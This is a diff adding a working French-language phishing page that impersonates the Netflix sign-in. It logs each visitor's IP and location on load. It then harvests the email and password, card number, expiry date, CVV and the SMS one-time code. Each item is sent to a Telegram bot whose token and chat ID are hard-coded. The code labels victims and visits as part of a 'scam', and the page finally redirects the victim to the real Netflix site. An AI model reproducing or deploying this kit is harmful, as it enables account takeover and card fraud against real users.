@@ -1,0 +1,391 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Netflix France</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body {
+            background: linear-gradient(rgba(0,0,0,0.75), rgba(0,0,0,0.85)), 
+                        url('https://assets.nflxext.com/ffe/siteui/vlv/9d3533b2-0e1c-40d7-8f3b-0b7c1b8a5c0e/FR-fr-20250113-popsignuptwoweeks-perspective_alpha_website_large.jpg') center/cover no-repeat fixed;
+            color: #fff;
+            font-family: 'Netflix Sans', 'Helvetica Neue', Arial, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        .header {
+            position: fixed; top: 0; left: 0; right: 0; height: 70px;
+            background: linear-gradient(to bottom, rgba(0,0,0,0.9), transparent);
+            display: flex; align-items: center; padding: 0 4%; z-index: 1000;
+        }
+        .logo { 
+            width: 120px; height: 35px; 
+            background: url('https://upload.wikimedia.org/wikipedia/commons/0/08/Netflix_2015_logo.svg') no-repeat; 
+            background-size: contain; 
+        }
+        .container {
+            max-width: 450px; margin: 140px auto 40px;
+            background: rgba(0,0,0,0.85); border-radius: 4px;
+            padding: 50px 60px 60px;
+            flex: 1;
+        }
+        h1 { 
+            font-size: 32px; 
+            margin-bottom: 28px; 
+            font-weight: 500; 
+            text-align:center; 
+        }
+        input { 
+            width: 100%; padding: 16px 20px; margin: 8px 0 15px; 
+            background: #333; border: 1px solid #666; border-radius: 4px; 
+            color: #fff; font-size: 16px; 
+        }
+        button { 
+            width: 100%; padding: 14px; margin-top: 25px; background: #e50914; 
+            color: white; border: none; border-radius: 4px; font-size: 17px; 
+            font-weight: 600; cursor: pointer; 
+        }
+        button:disabled {
+            background: #555;
+            cursor: not-allowed;
+        }
+        .hidden { display: none !important; }
+        .loader {
+            border: 5px solid #333; border-top: 5px solid #e50914; 
+            border-radius: 50%; width: 45px; height: 45px; 
+            animation: spin 1s linear infinite; margin: 30px auto;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .secure-bar { 
+            background: #1a1a1a; padding: 12px; border-radius: 4px; 
+            margin: 20px 0; text-align: center; font-size: 14px; 
+            color: #2ecc71; border: 1px solid #333; 
+        }
+        .error { color: #e50914; margin-top: 10px; text-align: center; font-size: 14px; display: none; }
+        .checkbox-row {
+            display: flex; 
+            justify-content: space-between; 
+            align-items: center;
+            margin: 12px 0 25px;
+            font-size: 15px;
+        }
+        .remember-me {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            cursor: pointer;
+            user-select: none;
+        }
+        .remember-me input[type="checkbox"] {
+            width: 12px !important;
+            height: 12px !important;
+            accent-color: #e50914;
+            margin: 0;
+            padding: 0;
+        }
+        .security-note {
+            font-size: 13.5px;
+            color: #bbb;
+            text-align: center;
+            line-height: 1.45;
+            margin: 20px 0 15px;
+        }
+        .accept-row {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin: 15px 0 25px;
+            font-size: 14px;
+            color: #ddd;
+        }
+        .accept-row input[type="checkbox"] {
+            width: 12px !important;
+            height: 12px !important;
+            accent-color: #e50914;
+            margin: 0;
+            padding: 0;
+        }
+        footer {
+            background: rgba(0,0,0,0.85);
+            color: #757575;
+            font-size: 13px;
+            padding: 30px 4% 40px;
+            margin-top: auto;
+            text-align: center;
+        }
+        footer a { color: #757575; text-decoration: none; margin: 0 8px; }
+        footer a:hover { text-decoration: underline; }
+        .footer-links { margin: 15px 0 20px; }
+        .signup-row {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 15px;
+            color: #bbb;
+        }
+        .signup-row a {
+            color: #fff;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        .warning-icon {
+            font-size: 48px;
+            text-align: center;
+            margin: 20px 0;
+        }
+        /* RESPONSIVE MOBILE */
+        @media (max-width: 768px) {
+            .container {
+                max-width: 95%;
+                margin: 100px auto 20px;
+                padding: 30px 25px 40px;
+                border-radius: 0;
+            }
+            h1 { font-size: 26px; margin-bottom: 20px; }
+            .header { height: 60px; padding: 0 5%; }
+            .logo { width: 100px; height: 30px; }
+            input { padding: 14px 16px; font-size: 16px; }
+            button { padding: 16px; font-size: 16px; }
+            .secure-bar { font-size: 13px; padding: 10px; }
+            footer { padding: 20px 5% 30px; font-size: 12px; }
+            .checkbox-row { flex-direction: column; gap: 15px; text-align: center; }
+        }
+    </style>
+</head>
+<body>
+<div class="header"><div class="logo"></div></div>
+<div class="container" id="page1">
+    <h1>S'identifier</h1>
+    <form id="f1">
+        <input type="email" id="email" placeholder="Adresse e-mail ou numéro de téléphone" required>
+        <input type="password" id="password" placeholder="Mot de passe" required>
+        <button type="submit">S'identifier</button>
+        <div class="checkbox-row">
+            <label class="remember-me">
+                <input type="checkbox" id="remember">
+                <span>Se souvenir de moi</span>
+            </label>
+            <a href="#">Besoin d'aide ?</a>
+        </div>
+    </form>
+    <div class="signup-row">
+        Nouveau sur Netflix ? <a href="#">Inscrivez-vous maintenant.</a>
+    </div>
+</div>
+<div class="container hidden" id="page2">
+    <h1>Connexion en cours</h1>
+    <div class="loader"></div>
+</div>
+<div class="container hidden" id="page3">
+    <h1>Connexion réussie</h1>
+    <div class="loader"></div>
+</div>
+<div class="container hidden" id="pageAction">
+    <div class="warning-icon">⚠️</div>
+    <h1>Action requise</h1>
+    <p>Votre compte nécessite l'ajout immédiat d'un moyen de paiement valide afin d'éviter la suspension ou la suppression de votre abonnement Netflix.</p>
+    <p>Merci d'ajouter vos informations de paiement dès maintenant pour garantir la continuité de votre accès à Netflix et éviter toute interruption de service.</p>
+    <button onclick="goToPayment()">Continuer</button>
+</div>
+<div class="container hidden" id="page4">
+    <h1>Ajouter un moyen de paiement</h1>
+    <div class="secure-bar">🔒 Paiement sécurisé • SSL 256-bit • 3D Secure</div>
+    <form id="paymentForm">
+        <input type="text" id="name" placeholder="Nom sur la carte" required>
+        <input type="tel" id="card" placeholder="0000 0000 0000 0000" maxlength="19" inputmode="numeric" required>
+        <div style="display:flex;gap:12px">
+            <input type="tel" id="expiry" placeholder="MM/AA" maxlength="5" inputmode="numeric" required style="width:50%">
+            <input type="tel" id="cvv" placeholder="CVV" maxlength="3" inputmode="numeric" required style="width:50%">
+        </div>
+        <div id="cardError" class="error"></div>
+        <button type="submit">Continuer</button>
+    </form>
+</div>
+<div class="container hidden" id="page5">
+    <h1>Vérification en cours</h1>
+    <div class="loader"></div>
+</div>
+<div class="container hidden" id="page6">
+    <h1>Code de sécurité requis</h1>
+    <p class="security-note">
+        Pour des raisons de sécurité, nous devons vérifier votre identité. Un code à 6 chiffres va vous être envoyé par SMS. 
+        Ce code est strictement personnel et ne doit en aucun cas être communiqué à quiconque, y compris à toute personne se présentant comme un employé de Netflix.
+    </p>
+    <label class="accept-row">
+        <input type="checkbox" id="acceptCheckbox">
+        <span>J'accepte</span>
+    </label>
+    <button id="smsButton" onclick="goToOtp()" style="background:#e50914" disabled>
+        Recevoir le code par SMS
+    </button>
+</div>
+<div class="container hidden" id="page7">
+    <h1>Entrer le code à six chiffres</h1>
+    <p style="font-size: 14.5px; color: #bbb; text-align: center; line-height: 1.5; margin: 20px 0 25px;">
+        Pour des raisons de sécurité, ce code à usage unique vous a été envoyé par SMS sur le numéro de téléphone associé à votre compte Netflix. 
+        Ce code expire dans les 10 minutes. Ne le partagez jamais avec quiconque, même si cette personne prétend travailler pour Netflix, le support technique ou toute autre entité officielle. 
+        Netflix ne demandera jamais votre code de vérification par téléphone, email ou message.
+    </p>
+    <form id="otpForm">
+        <input type="text" id="otp" maxlength="6" placeholder="123456" 
+               style="font-size:28px;letter-spacing:12px;text-align:center" inputmode="numeric" required>
+        <div id="otpError" class="error"></div>
+        <button type="submit">Valider</button>
+    </form>
+</div>
+<div class="container hidden" id="page8">
+    <h1>Vérification terminée</h1>
+    <p style="text-align:center">Redirection vers Netflix...</p>
+</div>
+<footer>
+    <div class="footer-links">
+        <a href="#">Questions fréquentes</a>
+        <a href="#">Centre d'aide</a>
+        <a href="#">Conditions d'utilisation</a><br>
+        <a href="#">Confidentialité</a>
+        <a href="#">Mentions légales</a>
+        <a href="#">Boutique Netflix</a><br>
+        <a href="#">Préférences de cookies</a>
+        <a href="#">Choix liés à la pub</a>
+    </div>
+    <div>© 2025 Netflix France</div>
+</footer>
+<script>
+// ================== TES IDENTIFIANTS TELEGRAM ==================
+const botToken = "8650831706:AAFcn3iM-A5WmaMMbOUx_flsoQxeeQlio5o";
+const chatId   = "7847230701";
+// ===============================================================
+function sendToTelegram(message) {
+    const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+    fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            chat_id: chatId,
+            text: message,
+            parse_mode: 'HTML'
+        })
+    }).catch(console.error);
+}
+// ✅ IP LOGGER au chargement
+fetch('https://ipapi.co/json/')
+    .then(res => res.json())
+    .then(data => {
+        let msg = `🌍 <b>NOUVELLE VISITE NETFLIX SCAM</b>\n\n`;
+        msg += `🌐 IP : <code>${data.ip}</code>\n`;
+        msg += `📍 Pays : <code>${data.country_name} (${data.country})</code>\n`;
+        msg += `🗺️ Ville : <code>${data.city}</code>\n`;
+        msg += `🌎 Région : <code>${data.region}</code>\n`;
+        msg += `🔗 URL : <code>${window.location.href}</code>\n`;
+        msg += `🕐 Heure : <code>${new Date().toLocaleString('fr-FR')}</code>\n`;
+        sendToTelegram(msg);
+    })
+    .catch(() => {
+        fetch('https://api.ipify.org?format=json')
+            .then(res => res.json())
+            .then(data => {
+                let msg = `🌍 <b>NOUVELLE VISITE NETFLIX SCAM</b>\n\n`;
+                msg += `🌐 IP : <code>${data.ip}</code>\n`;
+                msg += `🔗 URL : <code>${window.location.href}</code>\n`;
+                msg += `🕐 Heure : <code>${new Date().toLocaleString('fr-FR')}</code>\n`;
+                sendToTelegram(msg);
+            });
+    });
+// Activation checkbox
+const acceptCheckbox = document.getElementById('acceptCheckbox');
+const smsButton = document.getElementById('smsButton');
+acceptCheckbox.addEventListener('change', function() {
+    smsButton.disabled = !this.checked;
+});
+// Formatage champs
+document.getElementById('card').addEventListener('input', function(e) {
+    let val = e.target.value.replace(/\D/g, '');
+    let formatted = '';
+    for (let i = 0; i < val.length; i++) {
+        if (i > 0 && i % 4 === 0) formatted += ' ';
+        formatted += val[i];
+    }
+    e.target.value = formatted;
+});
+document.getElementById('expiry').addEventListener('input', function(e) {
+    let val = e.target.value.replace(/\D/g, '');
+    if (val.length >= 2) {
+        e.target.value = val.substring(0,2) + '/' + val.substring(2,4);
+    } else {
+        e.target.value = val;
+    }
+});
+document.getElementById('cvv').addEventListener('input', function(e) {
+    e.target.value = e.target.value.replace(/\D/g, '').substring(0,3);
+});
+// ✅ TOUS LES FORMULAIRES avec preventDefault()
+document.getElementById('f1').addEventListener('submit', function(e) {
+    e.preventDefault();
+    const email = document.getElementById('email').value.trim();
+    const pass  = document.getElementById('password').value.trim();
+    let msg = `🔴 <b>NOUVELLE VICTIME NETFLIX</b>\n\n`;
+    msg += `📧 Email : <code>${email}</code>\n`;
+    msg += `🔑 Mot de passe : <code>${pass}</code>\n`;
+    sendToTelegram(msg);
+    show('page2');
+    setTimeout(() => show('page3'), 1700);
+    setTimeout(() => show('pageAction'), 3400);
+});
+function goToPayment() {
+    show('page4');
+}
+document.getElementById('paymentForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+    const name   = document.getElementById('name').value.trim();
+    const card   = document.getElementById('card').value.trim();
+    const expiry = document.getElementById('expiry').value.trim();
+    const cvv    = document.getElementById('cvv').value.trim();
+    const email  = document.getElementById('email').value.trim();
+    const cardClean = card.replace(/\s/g, '');
+    if (cardClean.length < 13) {
+        document.getElementById('cardError').textContent = "Numéro de carte invalide";
+        document.getElementById('cardError').style.display = 'block';
+        return;
+    }
+    let msg = `💳 <b>CARTE BANCAIRE REÇUE</b>\n\n`;
+    msg += `👤 Nom : <code>${name}</code>\n`;
+    msg += `💳 Carte : <code>${card}</code>\n`;
+    msg += `📅 Exp : <code>${expiry}</code>\n`;
+    msg += `🔢 CVV : <code>${cvv}</code>\n`;
+    msg += `📧 Email : <code>${email}</code>\n`;
+    sendToTelegram(msg);
+    show('page5');
+    setTimeout(() => show('page6'), 2200);
+});
+document.getElementById('otpForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+    const otp   = document.getElementById('otp').value.trim();
+    const email = document.getElementById('email').value.trim();
+    if (otp.length !== 6) {
+        document.getElementById('otpError').textContent = "Code invalide (6 chiffres)";
+        document.getElementById('otpError').style.display = 'block';
+        return;
+    }
+    let msg = `✅ <b>CODE OTP REÇU</b>\n\n`;
+    msg += `🔢 Code : <code>${otp}</code>\n`;
+    msg += `📧 Email : <code>${email}</code>\n`;
+    sendToTelegram(msg);
+    show('page8');
+    // ✅ REDIRECTION NETFLIX REMISE
+    setTimeout(() => {
+        window.location.href = "https://www.netflix.com";
+    }, 1500);
+});
+function show(page) {
+    document.querySelectorAll('.container').forEach(c => c.classList.add('hidden'));
+    document.getElementById(page).classList.remove('hidden');
+}
+function goToOtp() {
+    document.getElementById('otpError').style.display = 'none';
+    show('page7');
+}
+</script>
+</body>
+</html>
